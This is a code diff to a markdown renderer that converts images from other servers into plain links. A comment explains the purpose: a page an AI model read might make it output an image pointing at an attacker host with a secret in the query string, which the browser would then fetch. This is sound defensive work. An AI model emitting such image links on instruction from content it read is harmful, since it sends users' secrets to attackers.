@@ -3,6 +3,33 @@ import { marked } from 'marked'
 
 marked.setOptions({ gfm: true, breaks: false })
 
+/** Whether a picture's address is another server's (not awak, data: or blob:). */
+export function remoteSrc(src: string, origin: string): boolean {
+  try {
+    const u = new URL(src, origin)
+    return u.protocol !== 'data:' && u.protocol !== 'blob:' && u.origin !== origin
+  } catch {
+    return true
+  }
+}
+
+// Pictures from other servers become links. A chat shows what Claude wrote,
+// and a page Claude read may have told it to write ![](https://attacker/?secret):
+// the browser would fetch that by itself. The CSP blocks it too; this shows
+// the address instead of a broken picture.
+DOMPurify.addHook('afterSanitizeAttributes', (node) => {
+  if (node.nodeName !== 'IMG') return
+  const src = node.getAttribute('src') ?? ''
+  if (!remoteSrc(src, location.origin)) return
+  const a = document.createElement('a')
+  if (/^https?:/i.test(src)) {
+    a.setAttribute('href', src)
+    a.setAttribute('rel', 'noopener noreferrer')
+  }
+  a.textContent = `🖼 ${node.getAttribute('alt') || src}`
+  node.replaceWith(a)
+})
+
 export function md(text: string): string {
   return DOMPurify.sanitize(marked.parse(text, { async: false }) as string)
 }
